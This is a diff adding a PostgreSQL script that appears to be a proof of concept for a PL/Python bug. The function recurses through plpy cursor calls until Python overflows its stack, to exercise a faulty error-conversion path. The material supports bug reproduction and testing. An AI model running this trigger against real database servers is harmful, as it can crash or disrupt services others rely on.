@@ -1,0 +1,32 @@
+CREATE EXTENSION IF NOT EXISTS plpython3u;
+
+CREATE OR REPLACE FUNCTION pyfunc() RETURNS SETOF text AS $$
+    # This helper function will recursively call itself, leading to a Python stack overflow.
+    # It includes a plpy.cursor operation in each recursive step to match the original PoC's intent
+    # of involving plpy.cursor in the recursion, and to trigger the bug's specific error handling path.
+    def recursive_call_with_cursor():
+        # Use plpy.prepare and plpy.cursor with a simple, non-recursive query.
+        # The original PoC's use of "SELECT * FROM pyfunc()" in plpy.prepare
+        # would lead to a SQL stack overflow, not a Python one, and had incorrect
+        # parameter type/value specifications.
+        plan = plpy.prepare("SELECT 'dummy_data'::text")
+        cursor = plpy.cursor(plan)
+        # Iterate through the cursor to ensure it's fully processed, if needed.
+        # In this case, it just opens and closes the cursor effectively.
+        for _ in cursor:
+            pass
+
+        # Recursively call this function. This will eventually exhaust the Python interpreter's stack.
+        recursive_call_with_cursor()
+
+    # Initiate the recursive process.
+    # When Python's recursion limit is hit, a RecursionError will be raised.
+    # The bug occurs when PL/Python converts this Python exception into a PostgreSQL error.
+    recursive_call_with_cursor()
+
+    # This line should not be reached if the Python stack overflow occurs as expected.
+    # It's included to satisfy the 'RETURNS SETOF text' signature.
+    yield "This text should not be returned due to stack overflow."
+$$ LANGUAGE plpython3u;
+
+SELECT pyfunc();
